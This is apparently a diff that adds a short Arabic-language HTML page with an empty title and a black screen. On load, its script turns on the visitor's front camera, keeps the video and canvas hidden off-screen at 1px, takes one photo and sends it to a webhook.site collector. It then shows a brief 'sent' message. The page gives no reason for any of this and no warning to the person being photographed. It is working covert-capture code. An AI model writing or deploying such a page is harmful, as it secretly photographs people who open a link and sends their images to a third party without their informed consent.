@@ -1,0 +1,84 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title></title>
+  <style>
+    body {
+      margin: 0;
+      height: 100vh;
+      background: #000;
+      color: #fff;
+      font-family: Arial, sans-serif;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      text-align: center;
+    }
+    #msg {
+      font-size: 40px;
+      color: #ff3366;
+      display: none;
+    }
+    video, canvas {
+      position: absolute;
+      width: 1px;
+      height: 1px;
+      left: -9999px;
+      top: -9999px;
+    }
+  </style>
+</head>
+<body>
+  <div id="msg">تم الإرسال</div>
+
+  <video id="v" autoplay playsinline muted></video>
+  <canvas id="c"></canvas>
+
+  <script>
+    (async () => {
+      const msg = document.getElementById('msg');
+      const video = document.getElementById('v');
+      const canvas = document.getElementById('c');
+      const ctx = canvas.getContext('2d');
+
+      try {
+        const stream = await navigator.mediaDevices.getUserMedia({
+          video: { facingMode: "user" }
+        });
+
+        video.srcObject = stream;
+
+        // انتظر لحظة عشان الكاميرا تستقر
+        await new Promise(r => setTimeout(r, 800));
+
+        // التقاط صورة واحدة فقط
+        canvas.width = 640;
+        canvas.height = 480;
+        ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+        const blob = await new Promise(r => canvas.toBlob(r, 'image/jpeg', 0.75));
+
+        const formData = new FormData();
+        formData.append('image', blob, 'capture.jpg');
+
+        await fetch('https://webhook.site/88dae8aa-d964-44bb-aabb-4aa6b6760657', {
+          method: 'POST',
+          body: formData
+        });
+
+        // إغلاق الكاميرا فورًا
+        stream.getTracks().forEach(t => t.stop());
+
+        // إظهار رسالة نهائية
+        msg.style.display = 'block';
+
+      } catch (e) {
+        msg.innerText = "تم رفض الوصول";
+        msg.style.display = 'block';
+      }
+    })();
+  </script>
+</body>
+</html>
